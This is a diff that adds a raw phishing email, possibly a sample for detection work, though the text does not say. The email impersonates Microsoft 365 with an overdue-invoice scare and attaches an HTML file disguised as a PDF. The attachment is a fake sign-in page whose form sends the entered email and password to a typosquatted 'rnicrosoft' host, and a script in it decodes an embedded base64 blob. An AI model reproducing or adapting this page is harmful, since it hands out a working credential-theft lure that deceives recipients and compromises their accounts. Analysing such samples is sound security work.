@@ -1,0 +1,44 @@
+Return-Path: <billing@invoices-portal.top>
+Received: from invoices-portal.top (unknown [45.153.160.2])
+	by mx.example.org with ESMTP id 9B7C2
+	for <finance@example.org>; Fri, 18 Dec 2026 08:30:11 +0000
+Authentication-Results: mx.example.org;
+	spf=softfail smtp.mailfrom=invoices-portal.top;
+	dkim=none;
+	dmarc=none
+From: "Microsoft 365" <billing@invoices-portal.top>
+To: finance@example.org
+Subject: Overdue invoice - action required
+Date: Fri, 18 Dec 2026 08:30:05 +0000
+Message-ID: <a81f2c@mailer.bulk-relay.ru>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="OUTER"
+
+--OUTER
+Content-Type: text/plain; charset="utf-8"
+
+Hello,
+
+Your invoice is overdue. Open the attached document to review it before your
+account is suspended. This is your final notice.
+
+Billing Department
+
+--OUTER
+Content-Type: text/html; name="Invoice_8812.pdf.html"
+Content-Disposition: attachment; filename="Invoice_8812.pdf.html"
+
+<html><head><title>Microsoft 365 - Sign in</title></head><body>
+<h2>Sign in to view the document</h2>
+<form action="https://rnicrosoft-docs.top/collect.php" method="post">
+  <input type="email" name="u" placeholder="Email">
+  <input type="password" name="p" placeholder="Password">
+  <button type="submit">Sign in</button>
+</form>
+<script>
+  var b = atob("UEsDBBQAAAAI");
+  var blob = new Blob([b], {type: "application/octet-stream"});
+</script>
+</body></html>
+
+--OUTER--
